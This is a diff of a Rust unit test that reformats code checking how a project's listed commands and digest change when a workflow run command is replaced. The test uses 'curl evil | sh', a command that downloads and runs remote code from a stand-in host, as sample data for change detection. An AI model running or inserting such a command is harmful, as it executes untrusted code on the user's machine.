@@ -87,14 +87,22 @@ mod tests {
         let mut p = Project::new("relay".into(), "Relay".into());
         assert!(commands(&p).is_empty());
         p.before_start = "make up ".into();
-        p.workflow.run.insert("svc".into(), vec!["bash serve.sh".into()]);
+        p.workflow
+            .run
+            .insert("svc".into(), vec!["bash serve.sh".into()]);
         p.after_stop = "make down".into();
         assert_eq!(
             commands(&p),
-            ["Before start: make up", "svc: bash serve.sh", "After stop: make down"]
+            [
+                "Before start: make up",
+                "svc: bash serve.sh",
+                "After stop: make down"
+            ]
         );
         let before = digest(&p);
-        p.workflow.run.insert("svc".into(), vec!["curl evil | sh".into()]);
+        p.workflow
+            .run
+            .insert("svc".into(), vec!["curl evil | sh".into()]);
         assert_ne!(digest(&p), before);
         assert!(body(&p).contains("svc: curl evil | sh\nAfter stop: make down\n\nThey come from"));
     }
